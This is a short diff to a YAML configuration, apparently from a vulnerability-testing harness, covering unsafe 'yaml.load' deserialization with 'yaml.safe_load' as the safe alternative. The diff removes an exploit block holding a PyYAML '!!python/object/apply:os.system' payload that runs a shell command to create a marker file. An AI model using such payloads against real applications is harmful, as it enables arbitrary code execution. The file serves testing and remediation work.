@@ -18,11 +18,7 @@ cve:
     fq_call: "yaml.load"
     safe_alternatives:
       - yaml.safe_load
-  exploit:
-    canonical_payload: |
-      !!python/object/apply:os.system ["touch /tmp/vexds_watch/pwned"]
 synth:
-  prompt_template: ""   # no longer read (decision 7)
   expected_entrypoint: "python app.py"
   # No server; the port is unused for CLI transports but the schema requires it.
   expected_port: 8196
